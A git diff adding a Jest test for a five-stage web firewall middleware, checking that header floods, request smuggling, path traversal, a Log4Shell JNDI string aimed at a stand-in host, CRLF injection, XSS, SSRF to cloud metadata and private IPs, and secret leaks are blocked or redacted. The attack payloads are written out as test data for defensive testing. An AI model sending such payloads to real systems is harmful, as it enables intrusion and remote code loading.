@@ -6,6 +6,7 @@ import {
   matchesIpOrCidr,
   checkEdgeBurstLimit,
   resetEdgeBurstCounters,
+  resetFirewallStrikes,
   assertAllowedEgressUrl,
   sanitizeEgressPayload,
 } from "../../src/middleware/firewall.middleware";
@@ -58,14 +59,20 @@ describe("5-Stage Server Firewall (Stages 1–5)", () => {
 
   beforeEach(() => {
     resetEdgeBurstCounters();
+    resetFirewallStrikes();
     delete process.env["FIREWALL_DENY_IPS"];
     delete process.env["FIREWALL_ALLOW_IPS"];
     delete process.env["FIREWALL_EDGE_MAX_REQ_PER_MIN"];
     delete process.env["FIREWALL_EDGE_TEST_ENFORCE"];
+    delete process.env["FIREWALL_STRIKE_TEST_ENFORCE"];
+    delete process.env["FIREWALL_STRIKE_BAN_THRESHOLD"];
   });
 
   afterEach(() => {
     resetEdgeBurstCounters();
+    resetFirewallStrikes();
+    delete process.env["FIREWALL_STRIKE_TEST_ENFORCE"];
+    delete process.env["FIREWALL_STRIKE_BAN_THRESHOLD"];
     if (savedEnv.deny !== undefined) process.env["FIREWALL_DENY_IPS"] = savedEnv.deny;
     else delete process.env["FIREWALL_DENY_IPS"];
     if (savedEnv.allow !== undefined) process.env["FIREWALL_ALLOW_IPS"] = savedEnv.allow;
@@ -314,6 +321,139 @@ describe("5-Stage Server Firewall (Stages 1–5)", () => {
     expect(out.debug).not.toContain("supersecret");
 
     expect(sanitizeEgressPayload({ vault_encryption_key: "abc", ok: true })).toEqual({ ok: true });
+  });
+
+  it("Hard Firewall Extensions (Stages 1–5): strike auto-ban, header flood, request smuggling, double-encoded WAF, CRLF, private/obfuscated SSRF, and secret DLP", () => {
+    // Stage 1: Header flood (>100 headers) -> 431
+    const floodHeaders: Record<string, string> = {};
+    for (let i = 0; i < 105; i++) floodHeaders[`x-h-${i}`] = "v";
+    const floodMock = createMockRes();
+    fivePhaseFirewall(
+      {
+        method: "GET",
+        originalUrl: "/api/health",
+        headers: floodHeaders,
+        ip: "198.51.100.10",
+      } as unknown as Request,
+      floodMock.res,
+      floodMock.next,
+    );
+    expect(floodMock.state.statusCode).toBe(431);
+
+    // Stage 2: Request smuggling (TE + CL together) -> 400 & WebDAV verb PROPFIND -> 405
+    const smuggleMock = createMockRes();
+    fivePhaseFirewall(
+      {
+        method: "POST",
+        originalUrl: "/api/health",
+        headers: { "transfer-encoding": "chunked", "content-length": "12" },
+        ip: "198.51.100.11",
+      } as unknown as Request,
+      smuggleMock.res,
+      smuggleMock.next,
+    );
+    expect(smuggleMock.state.statusCode).toBe(400);
+
+    const webdavMock = createMockRes();
+    fivePhaseFirewall(
+      {
+        method: "PROPFIND",
+        originalUrl: "/api/health",
+        headers: {},
+        ip: "198.51.100.11",
+      } as unknown as Request,
+      webdavMock.res,
+      webdavMock.next,
+    );
+    expect(webdavMock.state.statusCode).toBe(405);
+
+    // Stage 3: Double-encoded path traversal (%252e%252e%252f) & Log4Shell JNDI -> 403
+    const doubleEncMock = createMockRes();
+    fivePhaseFirewall(
+      {
+        method: "GET",
+        originalUrl: "/api/files/%252e%252e%252fetc/passwd",
+        headers: {},
+        ip: "198.51.100.12",
+      } as unknown as Request,
+      doubleEncMock.res,
+      doubleEncMock.next,
+    );
+    expect(doubleEncMock.state.statusCode).toBe(403);
+
+    const jndiMock = createMockRes();
+    fivePhaseFirewall(
+      {
+        method: "POST",
+        originalUrl: "/api/teacher/sections",
+        headers: {},
+        ip: "198.51.100.12",
+        body: { sectionName: "${jndi:ldap://evil.invalid/exploit}" },
+      } as unknown as Request,
+      jndiMock.res,
+      jndiMock.next,
+    );
+    expect(jndiMock.state.statusCode).toBe(403);
+
+    // Stage 4: CRLF injection in URI -> 400
+    const crlfMock = createMockRes();
+    fivePhaseFirewall(
+      {
+        method: "GET",
+        originalUrl: "/api/health%0d%0a\r\nSet-Cookie: hacked=1",
+        headers: {},
+        ip: "198.51.100.13",
+      } as unknown as Request,
+      crlfMock.res,
+      crlfMock.next,
+    );
+    expect(crlfMock.state.statusCode).toBe(400);
+
+    // Stage 1 + 3 Strike Auto-Ban: 3 attacks from attacker IP lock out even clean requests
+    process.env["FIREWALL_STRIKE_TEST_ENFORCE"] = "true";
+    process.env["FIREWALL_STRIKE_BAN_THRESHOLD"] = "3";
+    const attackerIp = "203.0.113.200";
+    for (let i = 0; i < 3; i++) {
+      const atk = createMockRes();
+      fivePhaseFirewall(
+        {
+          method: "GET",
+          originalUrl: "/api/health?q=<script>alert(1)</script>",
+          headers: {},
+          ip: attackerIp,
+        } as unknown as Request,
+        atk.res,
+        atk.next,
+      );
+      expect(atk.state.statusCode).toBe(403);
+    }
+    const afterBanClean = createMockRes();
+    fivePhaseFirewall(
+      {
+        method: "GET",
+        originalUrl: "/api/health",
+        headers: {},
+        ip: attackerIp,
+      } as unknown as Request,
+      afterBanClean.res,
+      afterBanClean.next,
+    );
+    expect(afterBanClean.state.statusCode).toBe(403);
+    expect(Number(afterBanClean.headers["retry-after"])).toBeGreaterThan(0);
+
+    // Stage 5: Obfuscated numeric IP & RFC1918 private SSRF blocked + Supabase secret/PEM redaction
+    expect(() => assertAllowedEgressUrl("http://2852039166/latest/meta-data")).toThrow(/SSRF/);
+    expect(() => assertAllowedEgressUrl("http://10.0.0.5/internal")).toThrow(/SSRF/);
+    expect(() => assertAllowedEgressUrl("http://192.168.1.1/router")).toThrow(/SSRF/);
+
+    const redacted = sanitizeEgressPayload({
+      note: "leaked sb_secret_ABCDEF1234567890xyz token",
+      cert: "-----BEGIN PRIVATE KEY-----\nMIIEvQIBADANBg\n-----END PRIVATE KEY-----",
+      forensics_decryption_key: "deadbeef",
+    }) as Record<string, unknown>;
+    expect(redacted["forensics_decryption_key"]).toBeUndefined();
+    expect(String(redacted["note"])).toContain("[REDACTED_SECRET_KEY]");
+    expect(String(redacted["cert"])).toContain("[REDACTED_PRIVATE_KEY]");
   });
 });
 
